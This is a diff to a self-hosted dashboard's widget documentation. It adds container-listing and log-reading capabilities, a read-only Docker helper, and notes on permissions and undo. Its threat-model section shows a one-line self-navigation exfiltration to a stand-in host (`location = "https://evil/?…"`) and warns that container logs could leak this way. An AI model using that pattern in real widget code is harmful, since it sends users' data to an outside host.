@@ -60,8 +60,10 @@ How installing works:
 ```
 
 `permissions.capabilities` asks for server-provided abilities: `system` (read CPU, memory, disk,
-temperature and host info) and `ping` (check whether URLs respond; status and latency only). Like
-hosts and secrets, the user approves them per widget.
+temperature and host info), `ping` (check whether URLs respond; status and latency only),
+`containers` (names, images, status, ports) and `logs` (the log of every container, which can contain
+private data). The last two need the optional helper. Like hosts and secrets, the user approves
+capabilities per widget.
 
 Prop types: `string`, `text` (multi-line), `number`, `boolean`, `select` (with `options`).
 
@@ -83,6 +85,9 @@ An HTML fragment placed in `<body>`. The SDK is available as `window.hosted`:
 | `hosted.openUrl(url)` | open an http(s) link in a new tab; only honoured during a real user click |
 | `await hosted.system()` | host stats: cpu, memory, disks, io, temps, info (needs capability `system`) |
 | `await hosted.ping(urls)` | `[{url, ok, status, ms}]`, reachability only (needs capability `ping`) |
+| `await hosted.containers()` | `[{id, name, image, state, status, health, created, project, ports}]` (needs capability `containers`) |
+| `await hosted.logs(name, {tail, since})` | `{container, lines: [{time, stream, text}], truncated}`; `tail` up to 500, `since` in Unix seconds (needs capability `logs`) |
+| `hosted.every(ms, fn)` | run `fn` now and every `ms`, pausing while the page is hidden; returns a stop function |
 | `hosted.sparkline(values, opts)` | inline SVG sparkline string (`width`, `height`, `color`, `min`, `max`, `fill`) |
 | `hosted.formatBytes(n)` | `1536` → `"1.5 KB"` |
 
@@ -105,13 +110,20 @@ switches themes. `.muted`, `.error` and `.label` classes are predefined. Uncaugh
   (`.lan`, `.local`, `.home.arpa`, bare names) and IP literals may resolve privately; loopback
   must be granted literally (`localhost`, `127.0.0.1`).
 
+- Containers: LabCanvas has no access to Docker. The helper (`app/helper.py`) holds the socket, has no
+  network, and answers two read-only questions over a private Unix socket. It leaves out environment
+  variables, labels and mounts.
+- Undo (`app/history.py`) can't widen access: it only brings back permissions the user had approved,
+  and a widget still can't use more than its current manifest declares. The AI has no undo tool.
+
 ### Known residual risks
 
 - **Self-navigation**: no sandbox flag or CSP directive stops a frame from navigating itself, so
   a malicious widget can leak data it was *legitimately given* (props, granted-host responses,
   its storage) once via `location = "https://evil/?…"`. The dashboard detects the second frame
   load, blanks the frame and flags it — but the request has already been sent. Secrets never
-  enter the frame, so they can't leak this way.
+  enter the frame, so they can't leak this way. Container logs do, so allow `logs` only for widgets
+  whose code you trust.
 - DNS check-then-connect is not pinned (TOCTOU) — a fast-flipping rebind could slip through.
 - There is one password and no roles: anyone signed in can use everything, including the AI chat
   (which spends the configured provider key).
